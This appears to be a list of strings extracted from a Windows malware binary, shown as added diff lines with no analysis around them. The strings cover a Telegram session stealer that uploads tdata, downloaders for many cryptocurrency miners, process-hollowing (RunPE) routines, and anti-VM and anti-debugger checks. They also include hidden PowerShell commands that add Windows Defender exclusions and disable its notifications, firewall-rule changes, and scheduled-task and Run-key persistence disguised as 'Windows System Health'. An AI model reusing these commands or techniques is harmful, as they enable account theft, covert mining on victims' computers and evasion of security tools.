+obs32
+obs
+streamlabs obs
+streamlabsobs
+xsplit.core
+xsplit.gamecaster
+twitchstudio
+fortniteclient-win64-shipping
+valorant-win64-shipping
+leagueclient
+leagueclientux
+league of legends
+cs2
+csgo
+r5apex
+modernwarfare
+gta5
+gtav
+eldenring
+witcher3
+cyberpunk2077
+overwatch
+overwatch2
+rocketleague
+dota2
+destiny2
+rdr2
+pubg
+tslgame
+searchhost
+searchui
+shellexperiencehost
+startmenuexperiencehost
+applicationframehost
+lockapp
+dwm
+textinputhost
+systemsettings
+installutil
+regasm
+runtimehost
+runtimehostdev
+securityhealthhost
+conhost
+csrss
+sihost
+taskmgr
+cmd
+powershell
+pwsh
+code
+devenv
+windowsterminal
+msedgewebview2
+iexplore
+arc
+[WMI] CollectCpu failed: 
+[WMI] CollectGpu failed: 
+antivirus
+[WMI] GetAntivirus failed: 
+[WMI] CollectPrivilegeLevel failed:  
+[WMI] CollectDeviceType failed: 
+[WMI] CollectOsArch failed: .
+[WMI] Hardware info collection completed: cpu=
+ gpu=
+ av= 
+STEAL_TELEGRAM: tdata not found.:
+STEAL_TELEGRAM: session keys zipped ({0} KB) and uploaded.
+STEAL_TELEGRAM error: 
+tdata
+.lock
+/api/telegram/upload?device=
+Telegram Desktop
+No valid tunnel hosts in: 
+[Tunnel] Started on 127.0.0.1:
+ servers configured)
+TunnelAccept
+TunnelHealth
+[Tunnel] Stopping...
+[Tunnel] Stopped.
+TunnelProbe
+[Tunnel] 
+[Tunnel] WARNING: all servers unreachable 
+— will use 
+ as fallback
+[Tunnel] Selected: 
+ms)
+[Tunnel] Server -
+ down 
+— probing alternatives in parallel...
+[Tunnel] No alternatives configured.
+[Tunnel] Switching 
+[Tunnel] All servers unreachable 
+— staying on -
+[Tunnel] Upgrading {0} ({1}ms) -> {2} ({3}ms)
+[Tunnel] Max connections (
+) reached, rejecting.
+TunnelRelay
+[Tunnel] Health check failed (
+) for 
+[Tunnel] HealthCheck error (continuing): 
+No valid tunnel endpoint: 
+Tunnel connect timeout (
+ms) to 
+CONNECT 
+auth failed
+WRONG TOKEN 
+— token in panel doesn't match VPS setup
+connect failed
+VPS can't reach pool 
+— check pool address
+port not allowed
+pool port blocked by VPS
+invalid target
+invalid pool address format
+TUNNEL ERROR: VPS unreachable 
+— check VPS IP/port (
+TUNNEL ERROR: 
+[Tunnel] Relay error: 
+[Tunnel] Relay unexpected error: 
+RuntimeHost.lnk
+runpe_cleanup_
+@echo off
+ping -n 3 127.0.0.1 >nul
+taskkill /F /PID 
+ 2>nul
+taskkill /F /IM RuntimeHost.exe 2>nul
+taskkill /F /IM SimpleRunPE.exe 2>nul
+taskkill /F /IM InstallUtil.exe 2>nul
+taskkill /F /IM RegAsm.exe 2>nul
+taskkill /F /IM RegSvcs.exe 2>nul
+taskkill /F /IM MSBuild.exe 2>nul
+taskkill /F /IM AppLaunch.exe 2>nul
+taskkill /F /IM AddInProcess.exe 2>nul
+taskkill /F /IM aspnet_compiler.exe 2>nul
+taskkill /F /IM msedgeupdate.exe 2>nul
+if exist "
+" rd /s /q "
+if exist "
+if exist "
+del "%~f0"
+Uninstall started. Persistence removed; cleanup will complete shortly.
+Uninstaller error: 
+Uninstall failed: 
+/c start /b "" "
+timeout after 
+open: 
+ (rc=
+PRAGMA query_only=ON;
+prepare: 
+step: 
+winsqlite3.dll not found
+exec rc=
+file:
+file:///
+file://
+null db
+Expected map at root of msgpack frame
+Truncated msgpack frame 
+— expected byte at position {0}, frame is {1} bytes
+Unsupported msgpack type: 0x{0:X2}
+Truncated msgpack frame 
+— expected {0} string bytes at position {1}, only {2} available
+https://1-xx123998xx.gleeze.com/data.txt(
+https://2-xx123998xx.gleeze.com/data.txt(
+https://3-xx123998xx.gleeze.com/data.txt(
+https://4-xx123998xx.gleeze.com/data.txt(
+https://5-xx123998xx.gleeze.com/data.txt(
+https://6-xx123998xx.gleeze.com/data.txt(
+https://7-xx123998xx.gleeze.com/data.txt(
+https://8-xx123998xx.gleeze.com/data.txt
+bzminer
+BzMiner
+https://www.bzminer.com/downloads/bzminer_v25.0.1b2_windows.zip
+H/s
+pearl
+ -w |
+ --nvidia 1 --amd 1 --intel 1 --igpu 0 --cpu 0 --cpu_threads 0 --nc 1 --http_enabled 1 --http_address 127.0.0.1 --http_port 
+http://127.0.0.1:
+/status
+total_hashrate
+miner_hr
+pool_hr
+accepted
+accepted_shares
+shares_accepted
+acc
+valid_solutions
+total_solutions
+rejected
+rejected_shares
+shares_rejected
+invalid
+invalid_shares
+rej
+rejected_solutions
+invalid_solutions
+stale_solutions
+pools
+power
+power_w
+power_watts
+total_power
+watts
+pwr
+.ptx
+.json
+.md
+.html
+readme
+license
+start
+no cuda
+no device
+no gpu
+not supported
+no opencl
+failed to initialize
+device enumeration
+no nvidia
+no amd
+no intel
+---
+stratum+ssl
+ssl
+stratum+tcp
+stratum+tcp://
+speed
+PRL
+PEARL
+ETHW
+ETC
+OCTA
+CAU
+RTH
+LRS
+RVN
+CLORE
+XNA
+MEOW
+NEOX
+BLOCX
+KAS
+ERG
+IRON
+ALPH
+NEXA
+RXD
+NOVO
+KLS
+NXL
+XEL
+DNX
+WART
+ZIL
+IXI
+LOG
+VRSC
+DINT
+KYL
+PEARLHASH
+ethw
+etchash
+ETCHASH
+octa
+OCTACASH
+canxium
+CANXIUM
+rethereum
+RETHER
+RETHEREUM
+larissa
+LARISSA
+rvn
+RAVEN
+RAVENCOIN
+clore
+xna
+NEURAI
+meowcoin
+MEOWCOIN
+neox
+NEOXA
+blocx
+gamepass
+GAMEPASS
+AIPG
+AIDEPIN
+kaspa
+KASPA
+ergo
+ERGO
+ironfish
+IRONFISH
+alph
+ALEPH
+ALEPHIUM
+nexa
+radiant
+RADIANT
+novo
+karlsen
+KARLSEN
+nexellia
+NEXELLIA
+xelis
+XELIS
+dynex
+DYNEX
+warthog
+WARTHOG
+zil
+ZILLIQA
+ixi
+IXIAN
+olhash
+OLHASH
+woodcoin
+WOODCOIN
+verus
+VERUS
+dint
+DINARTETHER
+kylacoin
+KYLACOIN
+gpus
+gpu
+miners
+GMiner
+https://github.com/develsoftware/GMinerRelease/releases/download/3.44/gminer_3_44_windows64.zip
+kawpow
+autolykos2
+kheavyhash
+BTG
+equihash144_5
+BEAM
+beamhash
+cuckoo29
+AETERNITY
+GRIN
+cuckatoo32
+GRIN-C32
+GRINC32
+CORTEX
+cortex
+equihash125_4
+equihash210_9
+BgoldPoW
+EQUIHASH
+--algo 
+ --server 
+ --port 
+ --user 
+ --pass x --api 
+ --color 0 --watchdog 0
+ --pers 
+ --proto stratum
+/stat
+total_hashrate_minute
+total_accepted_shares
+total_rejected_shares
+no compatible
+failed to init
+no available
++---+
+total_power_usage
+power_usage
+krig
+KRig[
+https://github.com/kryptex/krig-miner/releases/download/v1.1.1/krig-miner-1.1.1-win-x64.zip
+krig-miner
+pearlhash
+--url 
+ --api-port 
+ --api-host 127.0.0.1
+/metrics
+krig_miner_hashes_per_second
+krig_miner_tmads_per_second
+krig_miner_expected_opens_per_second!
+krig_miner_blocks_submitted_total
+no mineable gpu
+device enumeration failed
+no rocm
+usage:
+v1.
+GPU miner
+labels
+value
+^(?<name>[a-zA-Z_:][a-zA-Z0-9_:]*)(?:\{(?<labels>[^}]*)\})?\s+(?<value>[-+]?(?:\d+\.?\d*|\.\d+)(?:[eE][-+]?\d+)?)\s*$
+lolMinera
+https://github.com/Lolliedieb/lolMiner-releases/releases/download/1.98a/lolMiner_v1.98a_Win64.zip
+CFX
+UBQ
+ZCL
+FLUX
+GRAM
+TARI
+CTXC
+PYRIN
+TARIX
+CONFLUX
+AUTOLYKOS2
+OCTOPUS
+EQUI144_5
+C29AE
+FISHHASH
+KARLSENV2
+PYRINV2
+ETHASHB3
+SHA3X
+UBQHASH
+BEAM-III
+C30CTX
+C32
+algo=
+user=
+pers=
+ --tls off
+--config "
+" --watchdog exit --nocolor --apiport 
+ --apihost 127.0.0.1
+/api/v1/status
+TotalSpeed
+Total_Performance
+total_hashrate_raw
+hashrate_raw
+Session
+Performance_Summary
+Algorithms
+Accepted
+Rejected
+Total_Accepted
+Total_Rejected
+accepted_shares2
+rejected_shares2
+emergency.
+examples
+opencl devices found
+opencl init
+no suitable
+deselected or failed
+failed compatibility
+no vulkan
+vulkan not
+gpu not supported
+closing lolminer
+Power
+Total_Power_Usage
+miniz
+miniZ
+https://usc1.contabostorage.com/d46add0df8a847a68cd47cd65042a6bf:mine/miniZ.zip
+--par 
+144,5s
+ --url 
+ --pass x --smart-pers --telemetry 
+ --nocolour
+/getstat
+speed_sps
+speed_sps0
+gpu_power_usage
+beam2
+144,5
+125,4
+192,7
+cfx
+fishhash
+etc
+peakminer
+PeakMiner
+https://github.com/peakminer/peakminer/releases/download/v2.4.2/peakminer-2.4.2-windows-x86_64.zip
+--coin pearl --url 
+/summary
+hash_rate
+sol_hs
+power_draw
+no kernel image
+cuda error
+illegal instruction
+refusing to fall back to the 'portable' lane,
+refusing to fall back to the "portable" lane
+parsing configuration
+high-performance
+v2.
+SRBMiner-MULTI
+https://github.com/doktor83/SRBMiner-Multi/releases/download/3.5.1/SRBMiner-Multi-3-5-1-win64.zip
+1min
+5min
+15min
+1hr
+6hr
+12hr
+24hr
+device_miner_info
+gpu_info
+workers
+device_info
+hashrate_now
+current_hashrate
+hashrate_current
+hashrate_total_now
+hashrate_total_1min
+hashrate_total
+total_hash_rate
+hashrate_total_avg
+gpu_hashrate
+hashrate_gpu
+heavyhash
+VTC
+verthash
+FIRO
+firopow
+ZANO
+progpow_zano
+EPIC
+progpow_epic
+DCR
+blake3_decred
+DECRED
+karlsenhashv2
+QTC
+qhash
+RTM
+ghostrider
+EVR
+evrprogpow
+SERO
+progpow_sero
+meowpow
+verushash
+nxlhash
+sha3x
+xelishashv3
+PEPEW
+xelishashv2_pepew
+WOW
+cryptonight_gpu
+curvehash
+lyra2v2_webchain
+panthera
+phihash
+progpow_telestai
+rinhash
+walahash
+xhash
+--algorithm '
+ --disable-cpu --api-enable --api-port 
+ --extended-log
+/stats
+stats
+algorithms
+cpu
+total
+"\s*:\s*"([0-9]+(?:\.[0-9]+)?(?:[eE][+-]?[0-9]+)?)
+"\s*:\s*([0-9]+(?:\.[0-9]+)?(?:[eE][+-]?[0-9]+)?)
+accepted_count
+rejected_count
+shares
+"\s*:\s*([0-9]+)
+.cl
+.cu
+.sh
+example
+start_
+power_total
+asic_power
+^([0-9]+(?:\.[0-9]+)?(?:[eE][+-]?[0-9]+)?)
+seed must be 32 bytes
+seed 
+expandedPrivKey must be 64 bytes
+publicKey must be 32 bytes
+27742317777372353535851937790883648493
+outputLen
+managed
+aa.debugger.managed
+IsDebuggerPresent
+aa.debugger.isdebuggerpresent
+remote
+aa.debugger.remote
+ProcessDebugPort
+aa.debugger.debug_port
+ProcessDebugFlags
+aa.debugger.debug_flags
+aa.vm.reg_vmware_tools
+aa.vm.reg_vbox_additions
+aa.vm.reg_vbox_guest
+aa.vm.reg_vbox_service
+aa.vm.reg_vbox_sf
+HARDWARE\DEVICEMAP\Scsi\Scsi Port 0\Scsi Bus 0\Target Id 0\Logical Unit Id 0
+Identifier
+VBOX
+VMWARE
+QEMU
+aa.vm.scsi_identifier
+{0:X2}{1:X2}{2:X2}
+aa.vm.mac_oui
+root\cimv2
+SELECT Manufacturer,Model FROM Win32_ComputerSystem
+Manufacturer
+Model
+vmware
+virtualbox
+qemu
+xen
+innotek
+bochs
+aa.vm.wmi_computer
+SELECT Version,Manufacturer FROM Win32_BIOS
+Version
+vbox
+aa.vm.wmi_bios
+aa.sandbox.sleep_accel
+aa.sandbox.module
+SELECT TotalPhysicalMemory FROM Win32_ComputerSystem
+TotalPhysicalMemory
+cpu=
+aa.sandbox.low_resources
+aa.tools.process
+000569
+000C29
+001C14
+005056
+080027
+0A0027
+00155D
+00163E
+525400
+virtual
+hyper-v
+hyperv
+vmnet
+vbox host-only
+tap-
+tap 
+wsl
+wintun
+loopback
+docker
+npcap
+openvpn
+ollydbg
+x64dbg
+x32dbg
+windbg
+ntsd
+cdb
+dnspy
+dnspy.console
+ilspy
+de4dot
+dotpeek
+idaq
+idaq64
+idaw
+idaw64
+ida
+ida64
+ghidra
+radare2
+pestudio
+peview
+lordpe
+cffexplorer
+procmon
+procmon64
+procexp
+procexp64
+autoruns
+autorunsc
+regmon
+filemon
+tcpview
+wireshark
+fiddler
+charles
+mitmproxy
+apimonitor
+apimonitor-x86
+apimonitor-x64
+sbiedll.dll
+api_log.dll
+dir_watch.dll
+pstorec.dll
+vmcheck.dll
+wpespy.dll
+snxhk.dll
+cmdvrt32.dll
+cmdvrt64.dll"
+SOFTWARE\VMware, Inc.\VMware Tools
+SOFTWARE\Oracle\VirtualBox Guest Additions
+SYSTEM\CurrentControlSet\Services\VBoxGuest
+SYSTEM\CurrentControlSet\Services\VBoxService
+SYSTEM\CurrentControlSet\Services\VBoxSF
+installCache
+minerFolders
+proxy
+stealerTools
+programFilesX86
+dotNetHosts
+firewallEnabled
+firewallHost
+firewallMiner
+firewallProxy
+firewallStealer
+firewallDotNet
+customPaths
+customFirewallExes
+%SystemDrive%
+%ProgramFiles(x86)%
+%ProgramFiles%
+%ProgramData%
+%TEMP%
+%LOCALAPPDATA%
+%APPDATA%
+Microsoft.NET
+Framework64
+v4.0.30319
+Framework
+AppData
+Roaming
+Local
+Temp4
+SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths8
+SOFTWARE\Microsoft\Windows Defender\Exclusions\Processes8
+SOFTWARE\Microsoft\Windows NT\CurrentVersion\ProfileList
+ProfileImagePath
+S-1-5-18
+S-1-5-19
+S-1-5-20"
+Add-MpPreference -ExclusionPath @(
+) -ErrorAction SilentlyContinue;%
+Add-MpPreference -ExclusionProcess @(
+) -ErrorAction SilentlyContinue
+-NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command "
+SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions
+HideExclusionsFromLocalAdmins
+DisableLocalAdminMerge
+SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Paths
+SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Processes
+SOFTWARE\Policies\Microsoft\Windows Defender Security Center\Notifications
+DisableNotifications/
+-NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command "$p='HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender Security Center\Notifications';if(!(Test-Path $p)){New-Item -Path $p -Force|Out-Null};Set-ItemProperty -Path $p -Name DisableNotifications -Value 1 -Type DWord -Force"
+SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters\FirewallPolicy\StandardProfileV
+SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters\FirewallPolicy\PublicProfile
+SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters\FirewallPolicy\DomainProfile
+advfirewall firewall delete rule name="RuntimeCache" dir=in
+advfirewall firewall add rule name="RuntimeCache" dir=in action=allow remoteip=127.0.0.1 enable=yes profile=any
+advfirewall firewall delete rule name="RuntimeCache-v6" dir=in
+advfirewall firewall add rule name="RuntimeCache-v6" dir=in action=allow remoteip=::1 enable=yes profile=any
+\windows\systemapps\
+\windows\system32\
+\windows\syswow64\
+SecurityHealthHost
+\content.ie5\
+\microsoft\windows\caches\
+\caches\
+\lolminer\
+\srbminer
+\gminer\
+\miniz\
+prox
+peer
+cookie
+stealer
+telegram
+regsvcs
+msbuild
+applaunch
+addinprocess
+aspnet_compiler
+dotnet
+localhost
+::1
+advfirewall firewall delete rule name="
+" dir=out program="
+advfirewall firewall add rule name=" 
+" dir=out action=allow program="+
+" remoteip=127.0.0.1 enable=yes profile=any
+advfirewall firewall delete rule name="SecurityHealthHost-StratumLock" dir=out
+advfirewall firewall add rule name="SecurityHealthHost-StratumLock" dir=out action=block program="
+" remoteip=
+-NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command "New-NetFirewallRule -DisplayName 'SecurityHealthHost-StratumLock' -Direction Outbound -Program '
+' -Action Block -Protocol TCP -RemoteAddress '
+' -Profile Any -ErrorAction SilentlyContinue"
+out
+netsh.exe
+" dir=
+ program="
+ action=allow program="
+" enable=yes profile=any
+Outbound
+Inbound
+-NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command "New-NetFirewallRule -DisplayName '
+' -Direction 
+ -Program '
+' -Action Allow -Profile Any -ErrorAction SilentlyContinue"
+C:\Windows
+System32
+SysWOW64
+C:\
+InstallUtil.exe
+RegAsm.exe
+RegSvcs.exe
+MSBuild.exe
+AppLaunch.exe
+AddInProcess.exe
+aspnet_compiler.exe
+Windows System Health
+/sc onlogon /rl HIGHEST
+Windows System Health Monitor
+/sc onstart /delay 0001:00 /rl HIGHEST
+Windows System Health Check
+/sc minute /mo 5 /rl HIGHEST
+/rl HIGHEST
+/RL HIGHEST
+/create /tn "
+" /tr "
+/delete /tn "
+" /f
+/query /tn "-
+Software\Microsoft\Windows\CurrentVersion\Run
+WinSysCache
+WScript.Shell
+CreateShortcut
+TargetPath
+WorkingDirectory
+WindowStyle
+Save
+FinalReleaseComObject
+Watchdog: repaired missing persistence entries
+v2.0.50727
+services
+svchost
+wuauclt
+tiworker
+TrustedInstaller
+taskhost
+taskhostw
+userinit
+powershell_ise
+msiexec
+setup
+installer
+nuget
+vbcscompiler
+csc
+vbc
+rider64
+idea64
+clion64
+pycharm64
+webstorm64
+code - insiders
+agent
+jenkins
+hudson
+azp-agent
+runner
+MicrosoftEdgeUpdate
+OfficeClickToRun
+GoogleUpdate3
+Global\{{{0:X8}-{1:X4}-{2:X4}-{3:X4}-{4:X8}{5:X4}}}
+Global\{D4E7F2A1-3B5C-4E6D-8A9F-1C2D3E4F5A6B}
+Main fatal: 
+boot.executed
+Update loader: apply-update parentPid=
+Update loader: missing parent pid 
+— abort take-over
+Update loader: parent still running 
+— abort take-over
+Update loader: hollowing unavailable, running direct.
+hollow.fallback_direct
+loader.mutex_held
+Update loader: parent is hollow host pid=
+— waiting for legacy CLIENT_UPDATE
+Update loader: legacy parent still running 
+— skip take-over
+loader.host_alive
+[Watchdog] Active hollowed host detected 
+— skip re-hollow.9
+Update loader: legacy updater parent gone 
+— taking over
+Running in direct mode (hollowing unavailable).
+hollow.exe_missing
+hollow.exe_invalid
+Hollowing skipped: PE bitness mismatch (payload64=
+, processPtr=
+hollow.bitness_mismatch
+payload64=
+hollow.from_install
+hollow.host_unavailable
+hollow.exception
+hollow.self_missing
+hollow.from_self
+SeDebugPrivilege
+Hollowing OK: 
+unexpected: 
+Hollowing failed (
+ candidates tried). First error: 
+Hollowing failed: no host candidates found on disk.
+C:\Windows\System32
+kernel32.dll
+LoadLibraryW
+NDP{0:X4}{1:X4}
+NDP00000000
+CreateProcess failed. Win32Error: 
+PE too small: cannot read PE header offset.
+PE too small: cannot read ImageBase.%
+GetThreadContext failed. Win32Error: 
+ReadProcessMemory (baseAddress) failed. Win32Error: %
+NtUnmapViewOfSection failed. Status: 
+PE too small: cannot read SizeOfImage.
+PE too small: cannot read SizeOfHeaders.
+PE SizeOfImage out of range: 
+Insufficient physical memory for PE (need 
+ bytes, 
+ MB available)
+VirtualAllocEx not resolved.8
+VirtualAllocEx failed (preferred and NULL). Win32Error: W
+VirtualAllocEx at NULL succeeded but PE has no relocations - cannot use different base.
+WriteProcessMemory not resolved.1
+WriteProcessMemory (headers) failed. Win32Error: 
+PE too small: cannot read SizeOfOptionalHeader.
+PE SizeOfOptionalHeader out of range: 
+PE too small: cannot read NumberOfSections.
+PE too small: section table entry 
+ out of bounds.
+PE section 
+ raw data out of bounds.1
+WriteProcessMemory (section) failed. Win32Error: 
+WriteProcessMemory (entry) failed. Win32Error: 
+mscoree.dll
+SetThreadContext failed. Win32Error: 
+ResumeThread failed. Win32Error: 
+RunPE: Protect failed (non-fatal): 
+Type: 
+Message: 
+Inner: 
+StackTrace:
+Last Win32Error: 
+PE too small: cannot read OptionalHeader size.
+PE too small: cannot read AddressOfEntryPoint.
+ReadProcessMemory (ImageBase) failed. Win32Error: 
+VirtualAllocEx failed. Win32Error: 
+PE has no relocations - cannot use different base.
+WriteProcessMemory (PEB ImageBase) failed. Win32Error: 
